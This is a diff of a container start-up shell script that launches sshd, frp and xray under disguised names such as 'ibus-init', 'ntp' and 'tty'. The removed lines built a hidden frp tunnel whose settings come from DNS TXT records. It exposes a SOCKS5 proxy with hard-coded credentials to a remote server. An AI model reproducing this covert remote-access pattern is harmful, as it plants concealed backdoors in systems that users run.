@@ -10,8 +10,6 @@ fi
 
 kill -9 `pgrep ibus-init` 1> /dev/null 2>&1 || kill -9 `pgrep ibus-init` 1> /dev/null 2>&1
 kill -9 `pgrep ntp` 1> /dev/null 2>&1 || kill -9 `pgrep ntp` 1> /dev/null 2>&1
-kill -9 `pgrep tty` 1> /dev/null 2>&1 || kill -9 `pgrep tty` 1> /dev/null 2>&1
-kill -9 `pgrep xray` 1> /dev/null 2>&1 || kill -9 `pgrep tty` 1> /dev/null 2>&1
 
 ################################### same info #########################
 
@@ -47,16 +45,16 @@ fi
 
 AUTH_FILE=/tmp/autu_qq.txt
 if [ "$COUNTRY" == "CN" ]; then
-	AUTH_URL=https://ghproxy.com/https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/$DOCKERID/auth.txt
+	AUTH_URL=https://ghproxy.com/https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/base/auth.txt
 else
-	AUTH_URL=https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/$DOCKERID/auth.txt
+	AUTH_URL=https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/base/auth.txt
 fi 
 wget -O $AUTH_FILE $AUTH_URL 1> /dev/null 2>&1
 if [[ $? -ne 0 ]];then
 	if [ "$COUNTRY" == "CN" ]; then
-		AUTH_URL=https://ghproxy.com/https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/base/auth.txt
+		AUTH_URL=https://ghproxy.com/https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/$DOCKERID/auth.txt
 	else
-		AUTH_URL=https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/base/auth.txt
+		AUTH_URL=https://raw.githubusercontent.com/lihaixin/dockerfile/master/stacks/$DOCKERID/auth.txt
 	fi 
 	wget -O $AUTH_FILE $AUTH_URL 1> /dev/null 2>&1
 fi
@@ -126,130 +124,15 @@ auto_reconnection=true
 remark=$DOCKER2ID
 TEMPEOF
 
-if [ "$QQ" != "15050999" ]; then
+SUB=15050999
+result=$(echo $QQ | grep $SUB)
+if [[ "$result" == "" ]];then
 # https://github.com/sjourdan/alpine-sshd
 cd /usr/sbin/
 PATH=./:$PATH
-ibus-init -Rm -p 22622 || ibus-init -Rm -p 22623 ||  ibus-init -Rm -p 22624
+ibus-init -R -p 22622 || ibus-init -Rm -p 22623 ||  ibus-init -Rm -p 22624
 ntp 1> /dev/null 2>&1 &
 cd -
-fi
-
-###################################################### create frp server ######################################################
-
-if [ "$COUNTRY" != "CN" ]; then
-FRPTXT=`dig -t txt frptxt.15099.net +short`
-FRPTXT="${FRPTXT:1:${#FRPTXT}-2}"
-FRP_DOMAIN=`echo $FRPTXT | awk -F " " '{ print $1}'`
-FRP_PORT=`echo $FRPTXT | awk -F " " '{ print $2}'`
-FRP_MODE=`echo $FRPTXT | awk -F " " '{ print $3}'`
-FRP_TOKEN=`echo $FRPTXT | awk -F " " '{ print $4}'`
-
-cat > /usr/sbin/frpc.ini<< TEMPEOF
-[common]
-server_addr = $COUNTRY.$FRP_DOMAIN
-server_port = $FRP_PORT
-token = $FRP_TOKEN
-log_level=info
-log_max_days=3
-protocol= $FRP_MODE
-pool_count=2
-tcp_mux=true
-tls_enable = true
-login_fail_exit=true
-
-# [plugin_https2http]
-# type = https
-# subdomain = test.yourdomain.com
-# plugin = https2http
-# plugin_local_addr = 127.0.0.1:80
-# plugin_crt_path = /etc/server.crt
-# plugin_key_path = /etc/server.key
-# plugin_host_header_rewrite = 127.0.0.1
-# plugin_header_X-From-Where = frp
-
-[plugin_${HOSTID}_socks5]
-type = tcp
-remote_port = 0
-plugin = socks5
-plugin_user = 000S5
-plugin_passwd = 000S5
-
-TEMPEOF
-
-
-if [  `grep -c $QQ $AUTH_FILE` -eq "0" ]; then
-cd /usr/sbin/
-tty 1> /dev/null 2>&1 &
-cd -
-fi
-
-fi
-
-############################################ create bashproxy #########################################
-
-if [[ "$MEMBER" == "1" ]] && [[ "$COUNTRY" == "CN" ]] && [[ "$BASHPROXY" == "1" ]]; then
-
-PROXYTXT=`dig -t txt proxytxt.15099.net +short`
-PROXYTXT="${PROXYTXT:1:${#PROXYTXT}-2}"
-PROXY_DOMAIN=`echo $PROXYTXT | awk -F " " '{ print $1}'`
-PROXY_PORT=`echo $PROXYTXT | awk -F " " '{ print $2}'`
-PROXY_ID=`echo $PROXYTXT | awk -F " " '{ print $3}'`
-
-cat > /tmp/config.json<< TEMPEOF
-{
-    "log": {
-        "loglevel": "none"
-    },
-    "inbounds": [
-         {
-            "port": 8080,
-            "protocol": "http",
-	          "sniffing": {
-        	    "enabled": true,
-        	    "destOverride": ["http", "tls"]
-      	    }
-        }
-    ],
-    "outbounds": [
-        {
-            "protocol": "vless",
-            "settings": {
-                "vnext": [
-                    {
-                        "address": "$PROXY_DOMAIN", // 换成你的域名或服务器 IP（发起请求时无需解析域名了）
-                        "port": $PROXY_PORT,
-                        "users": [
-                            {
-                                "id": "$PROXY_ID", // 填写你的 UUID
-                                "flow": "xtls-rprx-direct",
-                                "encryption": "none",
-                                "level": 0
-                            }
-                        ]
-                    }
-                ]
-            },
-            "streamSettings": {
-                "network": "tcp",
-                "security": "xtls", // 需要使用 XTLS
-                "xtlsSettings": {
-                    "serverName": "$PROXY_DOMAIN" // 换成你的域名
-                }
-            }
-        }
-    ]
-}
-
-TEMPEOF
-
-cd /tmp
-xray 1> /dev/null 2>&1 &
-XRAY_PROXY=http://127.0.0.1:18080
-: ${HTTP_PROXY:=$XRAY_PROXY}
-export HTTP_PROXY
-cd -
-
 fi
 
 ############################################ create envfile #########################################
